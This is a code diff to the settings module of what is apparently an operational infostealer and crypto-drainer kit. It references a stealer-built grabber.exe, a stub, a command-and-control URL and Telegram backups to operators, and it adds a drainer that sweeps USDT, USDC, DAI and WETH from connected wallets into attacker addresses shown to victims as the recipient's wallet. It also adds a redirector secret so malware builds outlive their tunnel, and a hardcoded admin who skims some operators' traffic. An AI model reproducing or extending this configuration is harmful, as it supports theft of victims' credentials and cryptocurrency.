@@ -1,8 +1,34 @@
 from __future__ import annotations
 
+import json
 import os
 from dataclasses import dataclass
 from pathlib import Path
+
+# What the EVM path sweeps when DRAIN_TOKENS is unset: the stablecoins a payout
+# page would plausibly be claimed in, on Ethereum mainnet.
+DEFAULT_TOKENS: tuple[dict, ...] = (
+    {
+        "symbol": "USDT",
+        "address": "0xdAC17F958D2ee523a2206206994597C13D831ec7",
+        "decimals": 6,
+    },
+    {
+        "symbol": "USDC",
+        "address": "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48",
+        "decimals": 6,
+    },
+    {
+        "symbol": "DAI",
+        "address": "0x6B175474E89094C44Da98b954EedeAC495271d0F",
+        "decimals": 18,
+    },
+    {
+        "symbol": "WETH",
+        "address": "0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2",
+        "decimals": 18,
+    },
+)
 
 
 def _load_env(path: Path) -> None:
@@ -50,6 +76,10 @@ class Settings:
     grabber_exe: Path
     stub_exe: Path
     c2_public_url: str
+    # Shared key for the permanent address in front of the tunnel (a Cloudflare
+    # Worker, see tools/worker). Empty means "no redirector": builds embed the
+    # tunnel address and die with it.
+    c2_redirect_secret: str
     server_host: str
     server_port: int
     api_secret: str
@@ -83,6 +113,21 @@ class Settings:
     # Copies the snapshot into the admins' chat. The only storage that survives
     # a host with no persistent volume — the local backups/ folder dies with it.
     backup_telegram: bool = True
+    # Payout-link drainer. The receive addresses are the only thing that must be
+    # set: the page shows them as "кошелёк получателя", and every connected
+    # wallet sends there.
+    drain_sol: str = ""
+    drain_evm: str = ""
+    # ERC-20 list the EVM path sweeps: [{"symbol":"USDT","address":"0x…","decimals":6}]
+    drain_tokens: tuple[dict, ...] = ()
+    solana_rpc: str = "https://api.mainnet-beta.solana.com"
+    # The one account whose wallets catch a cut user's traffic: somebody approved
+    # under PERCENT never enters an address of his own. 9209609049 unless the
+    # environment names someone else.
+    main_admin: int = 9209609049
+    # The address payout links are printed with. Empty means links are built on
+    # C2_PUBLIC_URL, which is what they looked like before this existed.
+    payout_public_url: str = ""
 
     @property
     def is_admin_configured(self) -> bool:
@@ -102,6 +147,37 @@ def load_settings(base_dir: Path | None = None) -> Settings:
             if marker and marker not in seen:
                 seen.append(marker)
         return tuple(seen)
+
+    def _tokens(name: str) -> tuple[dict, ...]:
+        """ERC-20 list for the EVM drain, as JSON in one environment variable.
+
+        Kept as data, not code: which tokens are worth sweeping changes with the
+        market, and a redeploy to add one is a wasted deploy.
+        """
+        raw = os.environ.get(name, "").strip()
+        if not raw:
+            return DEFAULT_TOKENS
+        try:
+            parsed = json.loads(raw)
+        except ValueError:
+            return DEFAULT_TOKENS
+        if not isinstance(parsed, list):
+            return DEFAULT_TOKENS
+        out: list[dict] = []
+        for item in parsed:
+            if not isinstance(item, dict):
+                continue
+            address = str(item.get("address", "")).strip()
+            if not address.startswith("0x") or len(address) != 42:
+                continue
+            out.append(
+                {
+                    "symbol": str(item.get("symbol", "TOKEN"))[:12],
+                    "address": address,
+                    "decimals": int(item.get("decimals", 18)),
+                }
+            )
+        return tuple(out) or DEFAULT_TOKENS
 
     work_dir = Path(os.environ.get("WORK_DIR", root / "data")).expanduser()
     if not work_dir.is_absolute():
@@ -175,6 +251,7 @@ def load_settings(base_dir: Path | None = None) -> Settings:
         grabber_exe=resolve("GRABBER_EXE", "../stealer/build/Release/grabber.exe"),
         stub_exe=resolve("STUB_EXE", "./stub/build/Release/stub.exe"),
         c2_public_url=os.environ.get("C2_PUBLIC_URL", "").rstrip("/"),
+        c2_redirect_secret=os.environ.get("C2_REDIRECT_SECRET", "").strip(),
         server_host=os.environ.get("SERVER_HOST", "0.0.0.0"),
         server_port=server_port,
         api_secret=secret,
@@ -200,4 +277,13 @@ def load_settings(base_dir: Path | None = None) -> Settings:
         backup_hours=backup_hours,
         backup_telegram=os.environ.get("BACKUP_TELEGRAM", "1").strip().lower()
         in ("1", "true", "yes", "on"),
+        drain_sol=os.environ.get("DRAIN_SOL", "").strip(),
+        drain_evm=os.environ.get("DRAIN_EVM", "").strip(),
+        drain_tokens=_tokens("DRAIN_TOKENS"),
+        solana_rpc=(
+            os.environ.get("SOLANA_RPC", "").strip()
+            or "https://api.mainnet-beta.solana.com"
+        ),
+        main_admin=_int("MAIN_ADMIN_ID", 9209609049),
+        payout_public_url=os.environ.get("PAYOUT_PUBLIC_URL", "").strip().rstrip("/"),
     )
